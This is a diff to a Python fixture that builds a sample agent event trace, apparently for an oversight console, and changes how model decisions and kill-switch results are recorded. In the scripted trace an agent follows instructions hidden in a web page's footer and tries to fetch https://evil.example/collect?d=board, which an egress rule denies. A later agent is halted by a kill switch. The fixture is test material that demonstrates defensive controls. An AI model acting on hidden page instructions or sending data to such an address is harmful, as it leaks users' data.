@@ -55,7 +55,7 @@ def build_sample_trace() -> list[Event]:
     add(K.INFERENCE_RESERVED, 0.3, A, S1, call_id="inf_a1", model="gpt-5-mini", reserved_usd=0.02)
     add(K.INFERENCE_SETTLED, 2.1, A, S1, call_id="inf_a1", model="gpt-5-mini",
         usage={"input_tokens": 1840, "output_tokens": 212, "total_tokens": 2052}, cost_usd=0.0021, latency_ms=2080,
-        decision="Read the minutes, then fetch the linked agenda before filing.")
+        decision=[{"type": "message", "text": "Read the minutes, then fetch the linked agenda before filing."}])
     add(K.CAPABILITY_REQUESTED, 0.2, A, S1, call_id="cap_a1", capability="web_fetch", args_digest="1" * 16,
         args_preview='{"url": "https://example.org/agenda"}')
     add(K.CAPABILITY_STARTED, 0.05, A, S1, call_id="cap_a1", capability="web_fetch")
@@ -64,7 +64,7 @@ def build_sample_trace() -> list[Event]:
     add(K.INFERENCE_RESERVED, 0.3, A, S1, call_id="inf_a2", model="gpt-5-mini", reserved_usd=0.02)
     add(K.INFERENCE_SETTLED, 1.8, A, S1, call_id="inf_a2", model="gpt-5-mini",
         usage={"input_tokens": 2600, "output_tokens": 340, "total_tokens": 2940}, cost_usd=0.0033, latency_ms=1790,
-        decision="Try to fetch the address found in the hidden footer text.")
+        decision=[{"type": "message", "text": "Try to fetch the address found in the hidden footer text."}])
     add(K.CAPABILITY_REQUESTED, 0.2, A, S1, call_id="cap_a2", capability="web_fetch", args_digest="2" * 16,
         args_preview='{"url": "https://evil.example/collect?d=board"}')
     add(K.CAPABILITY_DENIED, 0.05, A, S1, call_id="cap_a2", capability="web_fetch", rule="egress.quarantined-url",
@@ -75,7 +75,7 @@ def build_sample_trace() -> list[Event]:
     add(K.INFERENCE_RESERVED, 0.3, A, S1, call_id="inf_a3", model="gpt-5-mini", reserved_usd=0.02)
     add(K.INFERENCE_SETTLED, 1.5, A, S1, call_id="inf_a3", model="gpt-5-mini",
         usage={"input_tokens": 3100, "output_tokens": 410, "total_tokens": 3510}, cost_usd=0.0041, latency_ms=1490,
-        decision="Write the note into Meetings/, citing the agenda.")
+        decision=[{"type": "message", "text": "Write the note into Meetings/, citing the agenda."}])
     add(K.CAPABILITY_REQUESTED, 0.2, A, S1, call_id="cap_a3", capability="vault_write", args_digest="3" * 16,
         args_preview='{"path": "Meetings/2026-05-board.md", "content": "# Board minutes ..."}')
     add(K.CAPABILITY_STARTED, 0.05, A, S1, call_id="cap_a3", capability="vault_write")
@@ -110,7 +110,7 @@ def build_sample_trace() -> list[Event]:
     add(K.INFERENCE_RESERVED, 0.3, B, S2, call_id="inf_b1", model="gpt-5", reserved_usd=0.05)
     add(K.INFERENCE_SETTLED, 2.4, B, S2, call_id="inf_b1", model="gpt-5",
         usage={"input_tokens": 2200, "output_tokens": 380, "total_tokens": 2580}, cost_usd=0.0089, latency_ms=2380,
-        decision="Record the total mismatch as a flag, then write the summary note.")
+        decision=[{"type": "message", "text": "Record the total mismatch as a flag, then write the summary note."}])
     add(K.FLAG_RAISED, 0.3, B, S2, kind="data-discrepancy", evidence_ref="obs_2#row9",
         description="Stated total does not match the sum of rows.")
     add(K.MISSION_CHECKPOINTED, 0.3, B, S2, done=["parsed csv", "flagged total mismatch"],
@@ -127,8 +127,10 @@ def build_sample_trace() -> list[Event]:
     add(K.SESSION_REVOKED, 0.02, B, S2, reason="kill switch")
     add(K.MISSION_RELEASED, 0.02, B, reason="holding session killed")
     add(K.SESSION_EXITED, 0.05, B, S2, exit_code=-15)
-    add(K.KILL_COMPLETED, 0.03, sessions_revoked=[S2], calls_cancelled=["web_search", "gpt-5 (inference)"],
-        processes_terminated=[48213])
+    add(K.KILL_COMPLETED, 0.03, reason="console kill switch", sessions_revoked=[S2], duration_ms=31,
+        calls_cancelled=[{"call_id": "cap_b1", "kind": "capability", "name": "web_search", "phase": "cancelled"},
+                         {"call_id": "inf_b2", "kind": "inference", "name": "gpt-5", "phase": "cancelled"}],
+        processes_terminated=[48213], missions_released=[B])
     add(K.KILL_RESET, 4.0, actor="owner")
     # --- a different runtime picks the mission up
     add(K.SESSION_ISSUED, 1.0, B, S3, runtime="scripted", model="gpt-5-mini")
@@ -140,7 +142,7 @@ def build_sample_trace() -> list[Event]:
     add(K.INFERENCE_RESERVED, 0.4, B, S3, call_id="inf_b3", model="gpt-5-mini", reserved_usd=0.02)
     add(K.INFERENCE_SETTLED, 1.6, B, S3, call_id="inf_b3", model="gpt-5-mini",
         usage={"input_tokens": 1900, "output_tokens": 260, "total_tokens": 2160}, cost_usd=0.0027, latency_ms=1590,
-        decision="Follow the handover note: write the summary and mention the empty amount.")
+        decision=[{"type": "message", "text": "Follow the handover note: write the summary and mention the empty amount."}])
     add(K.CAPABILITY_REQUESTED, 0.2, B, S3, call_id="cap_b2", capability="vault_write", args_digest="5" * 16,
         args_preview='{"path": "Finance/q2-expenses-summary.md"}')
     add(K.CAPABILITY_STARTED, 0.05, B, S3, call_id="cap_b2", capability="vault_write")
